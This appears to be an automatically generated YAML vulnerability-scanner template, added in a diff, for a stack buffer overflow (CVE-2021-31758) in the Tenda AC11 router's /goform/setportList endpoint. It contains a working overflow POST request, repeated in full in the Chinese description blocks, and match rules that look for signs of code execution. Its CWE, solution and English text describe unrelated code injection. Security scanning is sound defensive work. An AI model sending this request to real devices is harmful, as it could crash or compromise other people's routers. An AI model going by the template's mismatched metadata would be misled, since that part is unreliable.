@@ -1,0 +1,107 @@
+Id:
+VulnIde: 'vuln-Tss-5096'
+Name: '腾达路由器AC11-堆栈缓冲区溢出（CVE-2021-31758）'
+CVEId: 'CVE-2021-31758'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/goform/setportList'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/87.0.4280.66 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded;
+      Accept: */*
+      Referer: http://192.168.0.1/index.html
+    PostData: |-
+      module1=wifiBasicCfg&doubleBandUnityEnable=false&wifiTotalEn=true&wifiEn=true&wifiSSID=Tenda_B0E040&portList=1234aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa&wifiSecurityMode=WPAWPA2%2FAES&wifiPwd=Password12345&wifiHideSSID=false&wifiEn_5G=true&wifiSSID_5G=Tenda_B0E040_5G&wifiSecurityMode_5G=WPAWPA2%2FAES&wifiPwd_5G=Password12345&wifiHideSSID_5G=false&module2=wifiGuest&guestEn=false&guestEn_5G=false&guestSSID=Tenda_VIP&guestSSID_5G=Tenda_VIP_5G&guestPwd=&guestPwd_5G=&guestValidTime=8&guestShareSpeed=0&module3=wifiPower&wifiPower=high&wifiPower_5G=high&module5=wifiAdvCfg&wifiMode=bgn&wifiChannel=auto&wifiBandwidth=auto&wifiMode_5G=ac&wifiChannel_5G=auto&wifiBandwidth_5G=auto&wifiAntijamEn=false&module6=wifiBeamforming&wifiBeaformingEn=true&module7=wifiWPS&wpsEn=true&wanType=static
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      phpinfo()
+      uid=
+      root:x:0:0
+      eval(
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-94'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】腾达路由器AC11-堆栈缓冲区溢出（CVE-2021-31758）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E腾达路由器AC11-堆栈缓冲区溢出（CVE-2021-31758）%3C/h1%3E
+  %3Cp%3E在固件为02.03.01.104_CN的Tenda AC11设备上发现了一个问题。/goform/setportList 中的堆栈缓冲区溢出漏洞使攻击者可以通过精心设计的post请求在系统上执行任意代码。%3C/p%3E
+  %3Cp%3E详情可以见：%3Ca href="https://github.com/Yu3H0/IoT_CVE/tree/main/Tenda/CVE_2"%3Ehttps://github.com/Yu3H0/IoT_CVE/tree/main/Tenda/CVE_2%3C/a%3E%3C/p%3E
+  %3Cp%3Epoc：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /goform/setportList HTTP/1.1
+  Host: 192.168.0.1
+  Content-Length: 717
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/87.0.4280.66 Safari/537.36
+  Content-Type: application/x-www-form-urlencoded;
+  Accept: */*
+  Origin: http://192.168.0.1
+  Referer: http://192.168.0.1/index.html
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9
+  Connection: close
+  module1=wifiBasicCfg&doubleBandUnityEnable=false&wifiTotalEn=true&wifiEn=true&wifiSSID=Tenda_B0E040&portList=1234aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+  
+  【判定依据】代码执行回显特征即判定。
+  【语料来源】xsssql（xsssql/aid-6984）
+Solution: |-
+  避免将不可信输入传入 eval/包含/模板引擎，使用白名单路由；升级受影响框架。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106984
+  https://github.com/Yu3H0/IoT_CVE/tree/main/Tenda/CVE_2
+  https://github.com/Yu3H0/IoT_CVE/tree/main/Tenda/CVE_2%3C/a%3E%3C/p%3E
+  https://www.yuque.com/lemonlove7/wiki/pqsivr
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 腾达路由器AC11-堆栈缓冲区溢出（CVE-2021-31758）
+    Description: |
+      【语料描述】腾达路由器AC11-堆栈缓冲区溢出（CVE-2021-31758）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E腾达路由器AC11-堆栈缓冲区溢出（CVE-2021-31758）%3C/h1%3E
+      %3Cp%3E在固件为02.03.01.104_CN的Tenda AC11设备上发现了一个问题。/goform/setportList 中的堆栈缓冲区溢出漏洞使攻击者可以通过精心设计的post请求在系统上执行任意代码。%3C/p%3E
+      %3Cp%3E详情可以见：%3Ca href="https://github.com/Yu3H0/IoT_CVE/tree/main/Tenda/CVE_2"%3Ehttps://github.com/Yu3H0/IoT_CVE/tree/main/Tenda/CVE_2%3C/a%3E%3C/p%3E
+      %3Cp%3Epoc：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /goform/setportList HTTP/1.1
+      Host: 192.168.0.1
+      Content-Length: 717
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/87.0.4280.66 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded;
+      Accept: */*
+      Origin: http://192.168.0.1
+      Referer: http://192.168.0.1/index.html
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9
+      Connection: close
+      module1=wifiBasicCfg&doubleBandUnityEnable=false&wifiTotalEn=true&wifiEn=true&wifiSSID=Tenda_B0E040&portList=1234aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+      
+      【判定依据】代码执行回显特征即判定。
+      【语料来源】xsssql（xsssql/aid-6984）
+    Solution: |
+      避免将不可信输入传入 eval/包含/模板引擎，使用白名单路由；升级受影响框架。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Code Injection (xsssql aid-6984)
+    Description: |
+      [Corpus] Code Injection in the component described by the article (aid-6984). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Avoid feeding untrusted input into eval/include/template engines; use allowlisted routing and upgrade affected frameworks.
+    AffectedProducts: ""
